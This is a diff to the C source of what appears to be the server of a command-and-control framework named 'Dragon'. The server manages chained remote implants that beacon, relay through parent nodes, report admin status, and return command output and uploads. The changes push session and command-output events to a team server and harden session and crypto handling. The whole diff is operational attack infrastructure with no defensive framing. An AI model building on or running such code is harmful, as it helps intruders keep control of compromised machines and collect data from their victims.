@@ -23,6 +23,9 @@
 #include "crypto_dragon.h"
 #include "transport.h"
 #include "malleable_profile.h"
+#include "control_socket.h"
+#include "cmd_output.h"
+#include "task_queue.h"
 #include <sodium.h>
 
 #define MAX 2048
@@ -119,6 +122,7 @@ typedef struct {
     struct sockaddr_in address;
     int level;
     char listener_name[32];
+    int  listener_port;
     char *status;
     char *test;
     time_t last_beacon;
@@ -153,6 +157,8 @@ typedef struct {
     int profile_received;
     int beacon_timeout;
     RemoteListener *remote_listeners;
+    int is_admin;
+    char real_transport[16]; /* actual transport between this node and its parent */
 } CLIENT;
 
 CLIENT* clients[MAX_CLIENTS];
@@ -197,7 +203,8 @@ typedef struct GlobalListener {
     char name[32];
     int port;
     char transport[16];
-    int client_id;        
+    int client_id;
+    char client_hex_id[ID_LEN];   /* hex hash of the owning client ("" for server) */
     malleable_profile_t profile;
     struct GlobalListener *next;
 } GlobalListener;
@@ -205,20 +212,27 @@ typedef struct GlobalListener {
 GlobalListener *g_all_listeners = NULL;
 pthread_mutex_t g_listener_registry_mutex = PTHREAD_MUTEX_INITIALIZER;
 
-void registry_add_listener(const char *name, int port, const char *transport, int client_id, const malleable_profile_t *prof) {
+void registry_add_listener(const char *name, int port, const char *transport,
+                           int client_id, const char *client_hex_id,
+                           const malleable_profile_t *prof) {
     pthread_mutex_lock(&g_listener_registry_mutex);
-    
+
     GlobalListener *gl = malloc(sizeof(GlobalListener));
     snprintf(gl->name, sizeof(gl->name), "%s", name);
     gl->port = port;
     snprintf(gl->transport, sizeof(gl->transport), "%s", transport);
     gl->client_id = client_id;
+    if (client_hex_id)
+        strncpy(gl->client_hex_id, client_hex_id, ID_LEN - 1);
+    else
+        gl->client_hex_id[0] = '\0';
+    gl->client_hex_id[ID_LEN - 1] = '\0';
     if (prof) gl->profile = *prof;
     else memset(&gl->profile, 0, sizeof(gl->profile));
-    
+
     gl->next = g_all_listeners;
     g_all_listeners = gl;
-    
+
     pthread_mutex_unlock(&g_listener_registry_mutex);
 }
 
@@ -259,7 +273,7 @@ void registry_remove_all_for_client(int client_id) {
 
 int registry_name_exists(const char *name) {
     pthread_mutex_lock(&g_listener_registry_mutex);
-    
+
     GlobalListener *gl = g_all_listeners;
     while (gl) {
         if (strcmp(gl->name, name) == 0) {
@@ -268,7 +282,23 @@ int registry_name_exists(const char *name) {
         }
         gl = gl->next;
     }
-    
+
+    pthread_mutex_unlock(&g_listener_registry_mutex);
+    return 0;
+}
+
+/* find the transport type of a listener by name */
+int registry_get_transport(const char *name, char *out, size_t out_sz) {
+    pthread_mutex_lock(&g_listener_registry_mutex);
+    GlobalListener *gl = g_all_listeners;
+    while (gl) {
+        if (strcmp(gl->name, name) == 0) {
+            snprintf(out, out_sz, "%s", gl->transport);
+            pthread_mutex_unlock(&g_listener_registry_mutex);
+            return 1;
+        }
+        gl = gl->next;
+    }
     pthread_mutex_unlock(&g_listener_registry_mutex);
     return 0;
 }
@@ -276,19 +306,21 @@ int registry_name_exists(const char *name) {
 void registry_list_all() {
     pthread_mutex_lock(&g_listener_registry_mutex);
     
-    printf("\n=== All Listeners ===\n");
+    cmd_printf("\n=== All Listeners ===\n");
     GlobalListener *gl = g_all_listeners;
     if (!gl) {
-        printf("  (none)\n");
+        cmd_printf("  (none)\n");
     }
     while (gl) {
         if (gl->client_id == -1)
-            printf("  \"%s\" [%s] port %d (server)\n", gl->name, gl->transport, gl->port);
+            cmd_printf("  \"%s\" [%s] port %d (server)\n", gl->name, gl->transport, gl->port);
+        else if (gl->client_hex_id[0])
+            cmd_printf("  \"%s\" [%s] port %d (client %s)\n", gl->name, gl->transport, gl->port, gl->client_hex_id);
         else
-            printf("  \"%s\" [%s] port %d (client %d)\n", gl->name, gl->transport, gl->port, gl->client_id);
+            cmd_printf("  \"%s\" [%s] port %d (client %d)\n", gl->name, gl->transport, gl->port, gl->client_id);
         gl = gl->next;
     }
-    printf("=====================\n\n");
+    cmd_printf("=====================\n\n");
     
     pthread_mutex_unlock(&g_listener_registry_mutex);
 }
@@ -301,21 +333,21 @@ void registry_list_all() {
  * ====================================================================== */
 void list_clients() {
     pthread_mutex_lock(&clients_collection_mutex);
-    printf("\n[CLIENTS ONLINE]\n");
+    cmd_printf("\n[CLIENTS ONLINE]\n");
     for (int i = 0; i < MAX_CLIENTS; ++i) {
         if (clients[i] != NULL && clients[i]->status != NULL && strcmp(clients[i]->status, "active") == 0) {
-            time_t now = time(NULL);
-            double ago = difftime(now, clients[i]->last_beacon);
-            printf("Slot: %d\n", i);
-            printf("  ID: %s\n", clients[i]->id ? clients[i]->id : "N/A");
-            printf("  Father: %s\n", clients[i]->father);
-            printf("  Level: %d\n", clients[i]->level);
-            printf("  Transport: %s\n", clients[i]->trans ? clients[i]->trans->name : "N/A");
-            printf("  IP: %s\n", inet_ntoa(clients[i]->address.sin_addr));
-            printf("  Port: %d\n", ntohs(clients[i]->address.sin_port));
-            printf("  Last Beacon: %.0fs ago\n", ago);
-            printf("  Status: %s\n", clients[i]->status);
-            printf("-----------------------------------\n");
+            cmd_printf("Slot: %d\n", i);
+            cmd_printf("  ID: %s\n", clients[i]->id ? clients[i]->id : "N/A");
+            cmd_printf("  Father: %s\n", clients[i]->father);
+            cmd_printf("  Level: %d\n", clients[i]->level);
+            cmd_printf("  Transport: %s\n", clients[i]->real_transport[0] ? clients[i]->real_transport : (clients[i]->trans ? clients[i]->trans->name : "N/A"));
+            cmd_printf("  IP: %s\n", inet_ntoa(clients[i]->address.sin_addr));
+            cmd_printf("  Port: %d\n", ntohs(clients[i]->address.sin_port));
+            cmd_printf("  ListenerPort: %d\n", clients[i]->listener_port);
+            cmd_printf("  Admin: %s\n", clients[i]->is_admin ? "true" : "false");
+            cmd_printf("  Last Beacon: %ld\n", (long)clients[i]->last_beacon);
+            cmd_printf("  Status: %s\n", clients[i]->status);
+            cmd_printf("-----------------------------------\n");
         }
     }
     pthread_mutex_unlock(&clients_collection_mutex);
@@ -376,7 +408,9 @@ int insert_into_db(CLIENT *new_client) {
     BSON_APPEND_UTF8(doc, "id", new_client->id);
     BSON_APPEND_UTF8(doc, "father", new_client->father);
     BSON_APPEND_UTF8(doc, "child", new_client->child);
-    if (new_client->trans && new_client->trans->name)
+    if (new_client->real_transport[0])
+        BSON_APPEND_UTF8(doc, "transport", new_client->real_transport);
+    else if (new_client->trans && new_client->trans->name)
         BSON_APPEND_UTF8(doc, "transport", new_client->trans->name);
     bson_t address;
     bson_init(&address);
@@ -392,6 +426,7 @@ int insert_into_db(CLIENT *new_client) {
                       ntohs(new_client->address.sin_port));
     BSON_APPEND_DOCUMENT(doc, "address", &address);
     BSON_APPEND_INT32(doc, "level", new_client->level);
+    BSON_APPEND_BOOL(doc, "is_admin", new_client->is_admin);
     BSON_APPEND_UTF8(doc, "status", new_client->status);
     BSON_APPEND_UTF8(doc, "test", "OLD");
     pthread_mutex_lock(&db_collection_mutex);
@@ -416,6 +451,7 @@ int insert_into_db(CLIENT *new_client) {
  * or NULL if not found.
  * ====================================================================== */
 const bson_t *get_client_by_id(char *id_client) {
+    if (!id_client) return NULL;
     bson_t *query = bson_new();
     BSON_APPEND_UTF8(query, "id", id_client);
     pthread_mutex_lock(&db_collection_mutex);
@@ -445,8 +481,16 @@ void get_client_from_document(const bson_t *doc, CLIENT *client) {
     if (!doc) { printf("Document is empty\n"); return; }
     bson_iter_t iter;
     if (bson_iter_init(&iter, doc)) {
-        if (bson_iter_find(&iter, "id"))
-            client->id = (char*)bson_iter_utf8(&iter, NULL);
+        if (bson_iter_find(&iter, "id")) {
+            /* strdup: bson_iter_utf8 returns a pointer inside the bson
+             * document which becomes dangling once the doc is freed.
+             * client->id is heap-allocated, so free the old one first. */
+            const char *db_id = bson_iter_utf8(&iter, NULL);
+            if (db_id) {
+                free(client->id);
+                client->id = strdup(db_id);
+            }
+        }
         if (bson_iter_find(&iter, "father")) {
             const char *val = bson_iter_utf8(&iter, NULL);
             strncpy(client->father, val, ID_LEN - 1);
@@ -459,10 +503,10 @@ void get_client_from_document(const bson_t *doc, CLIENT *client) {
         }
         if (bson_iter_find(&iter, "level"))
             client->level = bson_iter_int32(&iter);
-        if (bson_iter_find(&iter, "status"))
-            client->status = (char*)bson_iter_utf8(&iter, NULL);
-        if (bson_iter_find(&iter, "test"))
-            client->test = (char*)bson_iter_utf8(&iter, NULL);
+        /* status and test: use string literals set by caller after this
+         * function returns, so we skip the DB value (it may be stale). */
+        if (bson_iter_find(&iter, "is_admin"))
+            client->is_admin = bson_iter_bool(&iter) ? 1 : 0;
     } else {
         printf("Bson iter init failed\n");
     }
@@ -595,6 +639,12 @@ void *check_inactive_client(void *args) {
                        clients[i]->id ? clients[i]->id : "?",
                        clients[i]->level, elapsed);
                 clients[i]->status = "dead";
+                /* push event so the team server knows this session is gone */
+                if (clients[i]->id) {
+                    char ev[256];
+                    snprintf(ev, sizeof(ev), "session_lost:%s", clients[i]->id);
+                    ctrl_push_event(ev);
+                }
                 printf("Dragon: ");
                 fflush(stdout);
             }
@@ -632,6 +682,7 @@ int serialize_packet(PACKET_DRAGON *p, char *buffer) {
  * ====================================================================== */
 int deserialize_packet(PACKET_DRAGON *p, char *buffer) {
     memcpy(p->opCode, buffer, 6);
+    p->opCode[5] = '\0';  /* ensure opCode is always NUL-terminated */
     uint16_t payload_size_net;
     memcpy(&payload_size_net, buffer + 6, sizeof(payload_size_net));
     p->payload_size = ntohs(payload_size_net);
@@ -639,7 +690,11 @@ int deserialize_packet(PACKET_DRAGON *p, char *buffer) {
     memcpy(p->target_id, buffer + 9, ID_LEN);
     p->target_id[ID_LEN - 1] = '\0';
     memset(p->payload, 0, sizeof(p->payload));
-    if (p->payload_size > sizeof(p->payload)) return -1;
+    if (p->payload_size > sizeof(p->payload) - 1) {
+        fprintf(stderr, "[WARN] payload_size %u exceeds buffer, truncating\n",
+                p->payload_size);
+        p->payload_size = sizeof(p->payload) - 1;
+    }
     if (p->payload_size > 0)
         memcpy(p->payload, buffer + 9 + ID_LEN, p->payload_size);
     p->payload[sizeof(p->payload) - 1] = '\0';
@@ -660,11 +715,16 @@ int deserialize_packet(PACKET_DRAGON *p, char *buffer) {
 static int send_packet(transport_conn_t *conn, transport_t *trans,
                         uint8_t key[KEY_LEN],
                         const uint8_t iv[NONCE_LEN],
-                        dr_ctr_t *ctr64, 
+                        dr_ctr_t *ctr64,
                         uint8_t ck[KEY_LEN],
                         uint64_t *epoch,
                         const PACKET_DRAGON *pkt)
 {
+    if (!conn || !trans || !pkt) {
+        fprintf(stderr, "[send_packet] NULL argument (conn=%p trans=%p pkt=%p)\n",
+                (void*)conn, (void*)trans, (void*)pkt);
+        return -1;
+    }
     uint8_t plain[PLAINTEXT_SIZE] = {0};
     serialize_packet((PACKET_DRAGON *)pkt, (char *)plain);
     uint8_t wire[WIRE_FRAME_SIZE];
@@ -821,6 +881,7 @@ typedef struct ListeningSocket {
     pthread_t thread;
     int active;
     int occupied;
+    int thread_done;  /* set when listener_thread exits while occupied */
     struct ListeningSocket *next;
     CLIENT *client;
     malleable_profile_t profile;
@@ -885,20 +946,58 @@ void notify_parents_of_new_client(CLIENT *via,
  * Adds a CLIENT to the global clients[] array. Also updates the
  * father's child field. Locks clients_collection_mutex.
  * ====================================================================== */
+static void free_dead_client_slot(CLIENT *dead) {
+    if (!dead) return;
+    free_remote_listeners(dead->remote_listeners);
+    dead->remote_listeners = NULL;
+    if (dead->xfer_dl_fp) { fclose(dead->xfer_dl_fp); dead->xfer_dl_fp = NULL; }
+    free(dead->id);
+    free(dead);
+}
+
 static void add_client(CLIENT *c) {
     pthread_mutex_lock(&clients_collection_mutex);
+
+    /* If a dead entry with the same ID already exists, clean it up first
+     * so we don't end up with duplicate entries (e.g., L2 reconnection). */
+    if (c->id) {
+        for (int j = 0; j < MAX_CLIENTS; ++j) {
+            if (clients[j] && clients[j] != c
+                && clients[j]->id
+                && strcmp(clients[j]->id, c->id) == 0
+                && (clients[j]->status == NULL
+                    || strcmp(clients[j]->status, "active") != 0)) {
+                free_dead_client_slot(clients[j]);
+                clients[j] = NULL;
+            }
+        }
+    }
+
     int i;
     for (i = 0; i < MAX_CLIENTS; ++i) {
-        if (clients[i] == NULL || clients[i]->status == NULL
-            || (strcmp(clients[i]->status, "active") != 0
-                && clients[i]->level <= 1)) {
+        if (clients[i] == NULL) {
+            clients[i] = c;
+            clients[i]->status = "active";
+            break;
+        }
+        /* reuse any dead slot (regardless of level) */
+        if (clients[i]->status == NULL
+            || strcmp(clients[i]->status, "active") != 0) {
+            free_dead_client_slot(clients[i]);
             clients[i] = c;
             clients[i]->status = "active";
             break;
         }
     }
     pthread_mutex_unlock(&clients_collection_mutex);
-    if (i == MAX_CLIENTS) printf("Client list full!\n");
+    if (i == MAX_CLIENTS) {
+        printf("Client list full!\n");
+    } else if (c->id) {
+        /* push event so the team server knows about the new session */
+        char ev[256];
+        snprintf(ev, sizeof(ev), "new_session:%s:level=%d", c->id, c->level);
+        ctrl_push_event(ev);
+    }
 }
 
 /* =========================================================================
@@ -921,7 +1020,7 @@ static void send_req_listeners(int port, int level,
             if (level > 1) {
                 CLIENT *dst = return_client_by_id(client_id);
                 if (!dst) {
-                    printf("route unknown\n");
+                    cmd_printf("route unknown\n");
                     pthread_mutex_unlock(&list_mutex);
                     return;
                 }
@@ -931,7 +1030,7 @@ static void send_req_listeners(int port, int level,
                                             (uint8_t*)req.payload, 0,
                                             (uint8_t*)&req.payload,
                                             &blob_len) != 0) {
-                    printf("[ERROR] Payload encryption failed\n");
+                    cmd_printf("[ERROR] Payload encryption failed\n");
                     pthread_mutex_unlock(&list_mutex);
                     return;
                 }
@@ -939,9 +1038,9 @@ static void send_req_listeners(int port, int level,
             }
             if (send_packet(curr->client->conn, curr->client->trans, curr->client->key_tx, curr->client->iv_tx, &curr->client->tx_ctr, curr->client->ck_tx, &curr->client->tx_epoch, &req) == 0) {
                 create_pending_query(client_id, REQ_LISTENERS);
-                printf("Listeners list requested\n");
+                cmd_printf("Listeners list requested\n");
             } else {
-                printf("Error sending listener request\n");
+                cmd_printf("Error sending listener request\n");
             }
             break;
         }
@@ -970,7 +1069,7 @@ static void send_req_routes(int port, int level,
             if (level > 1) {
                 CLIENT *dst = return_client_by_id(client_id);
                 if (!dst) {
-                    printf("route unknown\n");
+                    cmd_printf("route unknown\n");
                     pthread_mutex_unlock(&list_mutex);
                     return;
                 }
@@ -981,7 +1080,7 @@ static void send_req_routes(int port, int level,
                                             req.payload_size,
                                             (uint8_t*)req.payload,
                                             &blob_len) != 0) {
-                    printf("payload encryption failed\n");
+                    cmd_printf("payload encryption failed\n");
                 }
                 req.payload_size = blob_len;
             }
@@ -989,9 +1088,9 @@ static void send_req_routes(int port, int level,
                              curr->client->key_tx, curr->client->iv_tx, &curr->client->tx_ctr, curr->client->ck_tx,
                              &curr->client->tx_epoch, &req) == 0) {
                 create_pending_query(client_id, REQ_ROUTES);
-                printf("Routes list requested\n");
+                cmd_printf("Routes list requested\n");
             } else {
-                printf("Error sending routes request\n");
+                cmd_printf("Error sending routes request\n");
             }
             break;
         }
@@ -1086,8 +1185,9 @@ void *handle_connection(void *args) {
     if (dragon_handshake_server(client->conn, client->trans,
                                      server_priv, ke, bi, ck) != 0) {
         printf("[CRYPTO] handshake failed\n");
-        client->trans->close(client->conn);
-        ls->occupied = 0;
+        if (client->conn) client->trans->close(client->conn);
+        client->conn = NULL;
+        if (ls->client == client || ls->client == NULL) ls->occupied = 0;
         free(connData);
         return NULL;
     }
@@ -1097,8 +1197,9 @@ void *handle_connection(void *args) {
         crypto_scalarmult_base(srv_pub, server_priv);
         if (!send_all(client->conn, client->trans, srv_pub, 32)) {
             printf("[CRYPTO] failed to send hs response for HTTP\n");
-            client->trans->close(client->conn);
-            ls->occupied = 0;
+            if (client->conn) client->trans->close(client->conn);
+            client->conn = NULL;
+            if (ls->client == client || ls->client == NULL) ls->occupied = 0;
             free(connData);
             return NULL;
         }
@@ -1142,19 +1243,30 @@ void *handle_connection(void *args) {
         char mac_address[18] = {0};
         char father_id[ID_LEN] = {0};
         char father_listener_name[32] = {0};
+        int  init_admin = 0;
         char *token = strtok(packet.payload, "|");
         if (token) strncpy(mac_address, token, sizeof(mac_address)-1);
         token = strtok(NULL, "|");
         if (token) strncpy(father_id, token, sizeof(father_id)-1);
         token = strtok(NULL, "|");
         if (token) strncpy(father_listener_name, token, sizeof(father_listener_name)-1);
- 
+        /* admin flag (4th field for level 2+, 3rd for level 1) */
+        token = strtok(NULL, "|");
+        if (token) {
+            init_admin = atoi(token);
+        } else if (packet.target_level <= 1 && father_listener_name[0] != '\0') {
+            /* level 1: strtok collapsed "||" so field 3 is admin */
+            init_admin = atoi(father_listener_name);
+            father_listener_name[0] = '\0';
+        }
+
         char client_id[ID_LEN];
         int  level = packet.target_level;
         generate_sha1_id(mac_address, client_id);
         printf("Generated Client ID: %s\n", client_id);
- 
+
         client->id = strdup(client_id);
+        client->is_admin = init_admin;
  
         memset(&packet, 0, sizeof(packet));
         strcpy(packet.opCode, "0x00");
@@ -1169,11 +1281,29 @@ void *handle_connection(void *args) {
         }
     } else {
         printf("Failed to receive init packet\n");
+        if (client->conn) client->trans->close(client->conn);
+        client->conn = NULL;
+        pthread_mutex_lock(&clients_collection_mutex);
+        for (int ci = 0; ci < MAX_CLIENTS; ci++) {
+            if (clients[ci] == client) { clients[ci] = NULL; break; }
+        }
+        pthread_mutex_unlock(&clients_collection_mutex);
+        free(client);
+        if (ls->client == client || ls->client == NULL) {
+            ls->client = NULL;
+            ls->occupied = 0;
+        }
+        return NULL;
     }
- 
+
     const bson_t *document = get_client_by_id(client->id);
     if (document) {
         get_client_from_document(document, client);
+        /* Client just (re)connected — force active regardless of DB state */
+        client->status = "active";
+        client->last_beacon = time(NULL);
+        printf("[RECONNECT] Client %s reconnected (level %d)\n",
+               client->id, client->level);
     } else {
         printf("Inserting to DB\n");
         insert_into_db(client);
@@ -1182,7 +1312,46 @@ void *handle_connection(void *args) {
     }
  
     int in_resp_stream = 0;
+    int decrypt_fail_streak = 0;
+    #define MAX_DECRYPT_FAILS 5
+
+    /* buffer to accumulate 0x02 response chunks for event push */
+    char  *resp_buf = NULL;
+    size_t resp_used = 0;
+    size_t resp_cap  = 0;
+    /* track the real source client id across 0x02 chunks (sub-client aware) */
+    char   resp_target_id[ID_LEN] = {0};
+    /* safety flush: timestamp of first unflushed chunk */
+    time_t resp_first_chunk_time = 0;
+    #define RESP_FLUSH_TIMEOUT 5  /* seconds */
+
     while (1) {
+        /* safety flush: if response buffer has been sitting for too long
+           without a terminator (e.g., terminator was lost), flush it now */
+        if (resp_used > 0 && resp_first_chunk_time > 0) {
+            time_t now = time(NULL);
+            if (now - resp_first_chunk_time >= RESP_FLUSH_TIMEOUT) {
+                fprintf(stderr, "[SAFETY-FLUSH] flushing %zu bytes for %s after %lds\n",
+                        resp_used, resp_target_id, (long)(now - resp_first_chunk_time));
+                resp_buf[resp_used] = '\0';
+                char *src_id = (resp_target_id[0] != '\0')
+                               ? resp_target_id
+                               : (client->id ? client->id : "unknown");
+                size_t ev_len = 16 + ID_LEN + resp_used + 2;
+                char *ev = malloc(ev_len);
+                if (ev) {
+                    snprintf(ev, ev_len, "command_output:%s:%s",
+                             src_id, resp_buf);
+                    ctrl_push_event(ev);
+                    free(ev);
+                }
+                resp_used = 0;
+                resp_target_id[0] = '\0';
+                resp_first_chunk_time = 0;
+                in_resp_stream = 0;
+            }
+        }
+
         PACKET_DRAGON pack;
         uint8_t _wire[WIRE_FRAME_SIZE];
         size_t received = 0;
@@ -1203,15 +1372,25 @@ void *handle_connection(void *args) {
             if (client->in_shell) continue;
             break;
         }
-        
+
         pthread_mutex_lock(&client->crypto_mu);
         uint8_t _plain[PLAINTEXT_SIZE];
         int dec_ok = dragon_decrypt_frame(client->key_rx, client->iv_rx, _wire, _plain, NULL);
         if (dec_ok != 0) {
-            fprintf(stderr, "[handle_connection] decrypt failed\n");
+            pthread_mutex_unlock(&client->crypto_mu);
+            decrypt_fail_streak++;
+            fprintf(stderr, "[handle_connection] decrypt failed (streak %d/%d, wire_ctr=%lu)\n",
+                    decrypt_fail_streak, MAX_DECRYPT_FAILS,
+                    (unsigned long)wire_ctr);
             if (client->in_shell) continue;
-            break;
+            if (decrypt_fail_streak >= MAX_DECRYPT_FAILS) {
+                fprintf(stderr, "[handle_connection] too many consecutive decrypt "
+                        "failures, stream likely corrupted - disconnecting\n");
+                break;
+            }
+            continue; /* skip this frame, try the next one */
         }
+        decrypt_fail_streak = 0; /* reset on success */
         client->last_rx_ctr = wire_ctr;
         uint64_t new_ep = wire_ctr / REKEY_INTERVAL;
         while (client->rx_epoch < new_ep) {
@@ -1246,13 +1425,17 @@ void *handle_connection(void *args) {
             char mac_address_sub[18] = {0};
             char father_id[ID_LEN]   = {0};
             char father_listener_name[32] = {0};
+            int  sub_admin = 0;
             char *token = strtok(pack.payload, "|");
             if (token) strncpy(mac_address_sub, token, sizeof(mac_address_sub)-1);
             token = strtok(NULL, "|");
             if (token) strncpy(father_id, token, sizeof(father_id)-1);
             token = strtok(NULL, "|");
             if (token) strncpy(father_listener_name, token, sizeof(father_listener_name)-1);
- 
+            /* admin flag (4th field) */
+            token = strtok(NULL, "|");
+            if (token) sub_admin = atoi(token);
+
             char client_id_sub[ID_LEN];
             generate_sha1_id(mac_address_sub, client_id_sub);
  
@@ -1273,6 +1456,16 @@ void *handle_connection(void *args) {
             new_client->id[ID_LEN-1] = '\0';
             strncpy(new_client->listener_name, client->listener_name, sizeof(new_client->listener_name) - 1);
             new_client->listener_name[sizeof(new_client->listener_name) - 1] = '\0';
+            new_client->listener_port = client->listener_port;
+            new_client->address = client->address;
+            new_client->is_admin = sub_admin;
+            /* resolve real transport from father listener name */
+            if (!registry_get_transport(father_listener_name,
+                    new_client->real_transport, sizeof(new_client->real_transport))) {
+                /* fallback: use relay transport */
+                snprintf(new_client->real_transport, sizeof(new_client->real_transport),
+                         "%s", client->trans ? client->trans->name : "N/A");
+            }
             add_client(new_client);
  
             notify_parents_of_new_client(client,
@@ -1383,8 +1576,43 @@ void *handle_connection(void *args) {
                     if (sub) sub->last_beacon = time(NULL);
                 }
             } else if (!strcmp(pack.opCode, "0x02")) {
-                if (decrypt_inner_payload_if_needed(&pack) != 0)
+                if (pack.target_level > 1) {
+                    fprintf(stderr, "[DBG-0x02] sub %s raw_sz=%u ",
+                            pack.target_id, pack.payload_size);
+                }
+                if (decrypt_inner_payload_if_needed(&pack) != 0) {
+                    if (pack.target_level > 1) {
+                        fprintf(stderr, "-> INNER DECRYPT FAILED\n");
+                        /* If we have buffered output for this sub-client,
+                         * flush it now — the terminator may be lost because
+                         * the client was marked dead (return_client_by_id
+                         * returned NULL) or keys desynced. */
+                        if (resp_used > 0 && resp_target_id[0] != '\0'
+                            && strcmp(resp_target_id, pack.target_id) == 0) {
+                            fprintf(stderr, "[SAFETY-FLUSH] decrypt fail for %s, flushing %zu bytes\n",
+                                    pack.target_id, resp_used);
+                            resp_buf[resp_used] = '\0';
+                            size_t fl = 16 + ID_LEN + resp_used + 2;
+                            char *fev = malloc(fl);
+                            if (fev) {
+                                snprintf(fev, fl, "command_output:%s:%s",
+                                         resp_target_id, resp_buf);
+                                ctrl_push_event(fev);
+                                free(fev);
+                            }
+                            resp_used = 0;
+                            resp_target_id[0] = '\0';
+                            resp_first_chunk_time = 0;
+                            in_resp_stream = 0;
+                        }
+                    }
                     continue;
+                }
+                if (pack.target_level > 1) {
+                    fprintf(stderr, "-> clear_sz=%u%s\n",
+                            pack.payload_size,
+                            pack.payload_size == 0 ? " [TERMINATOR]" : "");
+                }
                 if (pack.payload_size == 0) {
                     /* empty 0x02 = end-of-response terminator */
                     if (!in_resp_stream) {
@@ -1395,7 +1623,54 @@ void *handle_connection(void *args) {
                     putchar('\n');
                     fflush(stdout);
                     in_resp_stream = 0;
+
+                    /* push accumulated response as event */
+                    if (resp_buf && resp_used > 0) {
+                        resp_buf[resp_used] = '\0';
+                        /* use the real source id: for sub-clients it was
+                           saved from the data chunks, for direct clients
+                           fall back to the connection's own id */
+                        char *src_id = (resp_target_id[0] != '\0')
+                                       ? resp_target_id
+                                       : (client->id ? client->id : "unknown");
+                        size_t ev_len = 16 + ID_LEN + resp_used + 2;
+                        char *ev = malloc(ev_len);
+                        if (ev) {
+                            snprintf(ev, ev_len, "command_output:%s:%s",
+                                     src_id, resp_buf);
+                            ctrl_push_event(ev);
+                            free(ev);
+                        }
+                    }
+                    /* reset accumulation buffer and target tracker */
+                    resp_used = 0;
+                    resp_target_id[0] = '\0';
+                    resp_first_chunk_time = 0;
                 } else {
+                    /* determine the real source of this chunk */
+                    const char *chunk_src = (pack.target_level > 1 && pack.target_id[0] != '\0')
+                                            ? pack.target_id
+                                            : (client->id ? client->id : "");
+
+                    /* if the source changed mid-stream, flush the previous
+                       response so outputs from different clients don't mix */
+                    if (resp_used > 0 && resp_target_id[0] != '\0'
+                        && strcmp(resp_target_id, chunk_src) != 0) {
+                        resp_buf[resp_used] = '\0';
+                        size_t fl = 16 + ID_LEN + resp_used + 2;
+                        char *fev = malloc(fl);
+                        if (fev) {
+                            snprintf(fev, fl, "command_output:%s:%s",
+                                     resp_target_id, resp_buf);
+                            ctrl_push_event(fev);
+                            free(fev);
+                        }
+                        resp_used = 0;
+                        resp_target_id[0] = '\0';
+                        resp_first_chunk_time = 0;
+                        in_resp_stream = 0;
+                    }
+
                     if (!in_resp_stream) {
                         printf("\n[RESP %s:%d]\n",
                                inet_ntoa(client->address.sin_addr),
@@ -1404,6 +1679,28 @@ void *handle_connection(void *args) {
                     }
                     write(STDOUT_FILENO, pack.payload, pack.payload_size);
                     fflush(stdout);
+
+                    /* remember the real source client id for the event */
+                    strncpy(resp_target_id, chunk_src, ID_LEN - 1);
+                    resp_target_id[ID_LEN - 1] = '\0';
+
+                    /* accumulate chunk into resp_buf */
+                    size_t need = resp_used + pack.payload_size;
+                    if (need + 1 > resp_cap) {
+                        size_t newcap = resp_cap ? resp_cap * 2 : 4096;
+                        while (newcap < need + 1) newcap *= 2;
+                        char *tmp = realloc(resp_buf, newcap);
+                        if (tmp) {
+                            resp_buf = tmp;
+                            resp_cap = newcap;
+                        }
+                    }
+                    if (resp_buf && resp_used + pack.payload_size < resp_cap) {
+                        memcpy(resp_buf + resp_used, pack.payload, pack.payload_size);
+                        resp_used += pack.payload_size;
+                        if (resp_first_chunk_time == 0)
+                            resp_first_chunk_time = time(NULL);
+                    }
                 }
             } else if (!strcmp(pack.opCode, "0x0E")) {
                 if (decrypt_inner_payload_if_needed(&pack) != 0)
@@ -1418,6 +1715,19 @@ void *handle_connection(void *args) {
                         pq->buffer[pq->used] = '\0';
                         printf("\n[Listeners of %s]\n%s\n",
                                pack.target_id, pq->buffer);
+
+                        /* push event with listeners data */
+                        {
+                            size_t ev_len = 32 + ID_LEN + pq->used;
+                            char *ev = malloc(ev_len);
+                            if (ev) {
+                                snprintf(ev, ev_len, "client_listeners:%s:%s",
+                                         pack.target_id, pq->buffer);
+                                ctrl_push_event(ev);
+                                free(ev);
+                            }
+                        }
+
                         remove_pending_query(pq);
                         printf("\nDragon: ");
                         continue;
@@ -1449,6 +1759,19 @@ void *handle_connection(void *args) {
                         pq->buffer[pq->used] = '\0';
                         printf("\n[Routes of %s]\n%s\n",
                                pack.target_id, pq->buffer);
+
+                        /* push event with routes data */
+                        {
+                            size_t ev_len = 32 + ID_LEN + pq->used;
+                            char *ev = malloc(ev_len);
+                            if (ev) {
+                                snprintf(ev, ev_len, "client_routes:%s:%s",
+                                         pack.target_id, pq->buffer);
+                                ctrl_push_event(ev);
+                                free(ev);
+                            }
+                        }
+
                         remove_pending_query(pq);
                         printf("\nDragon: ");
                         continue;
@@ -1501,14 +1824,33 @@ void *handle_connection(void *args) {
                     for (int i = 0; i < MAX_CLIENTS; i++) {
                         if (clients[i] == target) { cid = i; break; }
                     }
-                    registry_add_listener(a_name, atoi(a_port), a_trans, cid, &g_profile);
+                    registry_add_listener(a_name, atoi(a_port), a_trans, cid,
+                                          target->id, &g_profile);
                     printf("\n[ACK] Listener '%s' started on %s (port %s, %s)\n",
                            a_name, pack.target_id, a_port, a_trans);
+
+                    {
+                        char ev[256];
+                        snprintf(ev, sizeof(ev),
+                                 "listener_ack:%s:ok:%s:%s:%s",
+                                 pack.target_id, a_name, a_port, a_trans);
+                        ctrl_push_event(ev);
+                    }
+
                     printf("Dragon: ");
                     fflush(stdout);
                 } else {
                     printf("\n[ACK] Listener '%s' FAILED on %s (port %s, %s)\n",
                            a_name, pack.target_id, a_port, a_trans);
+
+                    {
+                        char ev[256];
+                        snprintf(ev, sizeof(ev),
+                                 "listener_ack:%s:fail:%s:%s:%s",
+                                 pack.target_id, a_name, a_port, a_trans);
+                        ctrl_push_event(ev);
+                    }
+
                     printf("Dragon: ");
                     fflush(stdout);
                 }
@@ -1517,10 +1859,19 @@ void *handle_connection(void *args) {
                 if (decrypt_inner_payload_if_needed(&pack) != 0) continue;
                 uint8_t status = (pack.payload_size >= 1)
                                 ? (uint8_t)pack.payload[0] : 0;
-                if (status == 0)
+                if (status == 0) {
                     printf("[UPLOAD] Client has received correctly\n");
-                else
+                    char ev[128];
+                    snprintf(ev, sizeof(ev), "upload_ack:%s:ok",
+                             client->id ? client->id : "unknown");
+                    ctrl_push_event(ev);
+                } else {
                     printf("[UPLOAD] Error client side(status=%d)\n", status);
+                    char ev[128];
+                    snprintf(ev, sizeof(ev), "upload_ack:%s:fail:%d",
+                             client->id ? client->id : "unknown", status);
+                    ctrl_push_event(ev);
+                }
                 printf("\nDragon: "); fflush(stdout);
